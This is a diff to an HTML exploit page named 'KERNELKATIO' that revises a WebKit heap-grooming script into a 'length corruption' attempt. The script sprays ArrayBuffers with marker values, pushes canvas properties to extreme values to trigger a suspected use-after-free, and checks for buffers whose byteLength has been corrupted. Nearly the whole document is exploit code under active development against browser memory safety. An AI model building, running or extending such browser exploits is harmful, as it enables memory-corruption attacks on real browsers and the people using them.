@@ -2,17 +2,17 @@
 <html>
 <head>
     <meta charset="UTF-8">
-    <title>KERNELKATIO - GITHUB DELIVERY</title>
+    <title>KERNELKATIO - LENGTH CORRUPTION v3.7</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         h1 { font-size: 24px; }
         .log { margin-top: 20px; border: 1px solid #0f0; padding: 10px; min-height: 200px; }
-        .win { color: #00ff00; font-weight: bold; font-size: 1.2em; }
+        .win { color: #00ff00; font-weight: bold; font-size: 1.2em; text-shadow: 0 0 5px #0f0; }
         .fail { color: #ff0000; font-weight: bold; font-size: 1.2em; }
     </style>
 </head>
 <body>
-    <h1>KERNELKATIO ORACLE (DAZ-Safe)</h1>
+    <h1>KERNELKATIO: LENGTH CORRUPTION v3.7</h1>
     <div id="status">Initiating WebKit Heap Groom...</div>
     <div id="log" class="log"></div>
 
@@ -27,9 +27,9 @@
             document.getElementById('status').innerText = msg;
         }
 
-        function triggerOracle() {
+        function triggerLengthCorruption() {
             try {
-                log("Creating Canvas Object...");
+                log("Creating UAF Target (Canvas)...");
                 let canvas = document.createElement('canvas');
                 let ctx = canvas.getContext('2d');
 
@@ -38,32 +38,41 @@
                     ctx.save(); 
                 }
                 
-                log("Spraying FOREIGN (ArrayBuffer) with DAZ-Safe Marker (11.110011)...");
+                log("Spraying ArrayBuffers with specific size (728 bytes)...");
                 let spray = [];
-                let marker = 11.110011; 
+                let targetSize = 728; 
                 
-                for (let i = 0; i < 200; i++) {
-                    let ab = new ArrayBuffer(728); 
-                    let view = new Uint32Array(ab); 
-                    
-                    let f64 = new Float64Array(1);
-                    f64[0] = marker;
-                    let u32 = new Uint32Array(f64.buffer);
-                    
-                    for (let j = 0; j < view.length; j += 2) {
-                        view[j] = u32[0]; 
-                        view[j+1] = u32[1];
-                    }
+                for (let i = 0; i < 500; i++) { 
+                    let ab = new ArrayBuffer(targetSize);
+                    let view = new Uint32Array(ab);
+                    view[0] = 0x41414141; 
+                    view[1] = 0x42424242;
                     spray.push(ab);
                 }
                 
-                log("[ORACLE] Spray complete. Checking typed channel...");
-                let stale = ctx.globalAlpha; 
+                log("Attempting to corrupt ArrayBuffer length via Canvas properties...");
                 
-                if (Math.abs(stale - marker) < 0.0001) {
-                    log(`[ORACLE-WIN] Foreign reclaim detected! Value: ${stale}`, true);
-                } else {
-                    log(`[ORACLE-FAIL] Still reading default (${stale}). Reclaim blocked or misaligned.`, true);
+                for (let i = 0; i < spray.length; i++) {
+                    ctx.lineWidth = 0x7FFFFFFF; 
+                    ctx.globalAlpha = 0.99999;
+                    ctx.shadowBlur = 0x7FFFFFFF;
+                    ctx.miterLimit = 0x7FFFFFFF;
+                }
+
+                log("Checking if any ArrayBuffer length was corrupted...");
+                
+                let corrupted = false;
+                for (let i = 0; i < spray.length; i++) {
+                    if (spray[i].byteLength !== targetSize) {
+                        log(`[LENGTH-CORRUPTED] Found corrupted ArrayBuffer at index ${i}!`, true);
+                        log(`Old Size: ${targetSize}, New Size: ${spray[i].byteLength}`, true);
+                        corrupted = true;
+                        break;
+                    }
+                }
+
+                if (!corrupted) {
+                    log(`[CORRUPTION-FAIL] All ArrayBuffers retained their original size.`, true);
                 }
 
             } catch (e) { 
@@ -71,7 +80,7 @@
             }
         }
         
-        setTimeout(triggerOracle, 1000);
+        setTimeout(triggerLengthCorruption, 1000);
     </script>
 </body>
 </html>
